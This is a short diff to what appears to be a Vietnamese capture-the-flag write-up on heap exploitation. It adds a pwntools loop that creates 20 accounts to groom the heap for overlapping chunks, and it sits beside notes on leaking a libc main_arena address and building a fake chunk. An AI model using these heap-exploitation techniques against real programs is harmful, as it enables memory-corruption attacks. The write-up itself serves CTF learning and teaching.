@@ -131,4 +131,17 @@ Chương trình sẽ cắt một phần chunk trong đó để cấp phát.
 
 Chunk được cấp phát xong vẫn giữ nguyên `main_arena` bên trong. Chỉ cần nhập 8 BYTE không NULL thì có thể chạy print với format `%s` leak địa chỉ đằng sau.
 
+Script:
+Đầu tiên tạo 20 tài khoản để lúc sau tạo chunk size overlap.
+```py
+for i in range(20):
+    p.sendlineafter(b'choice:',b'1')
+    p.sendafter(b'username:',f'{i}'.encode())
+    p.sendafter(b'password:',f'{i}'.encode())
+    p.sendafter(b'number:',f'{i}'.encode())
+    p.sendlineafter(b'balance:',f'{i}'.encode())
+    p.sendlineafter(b'(MB):',f'{i}'.encode())
+    p.sendlineafter(b'minutes:',f'{i}'.encode())
+```
 
+Free 2 tài khoản để lúc sau thực hiện fake chunk
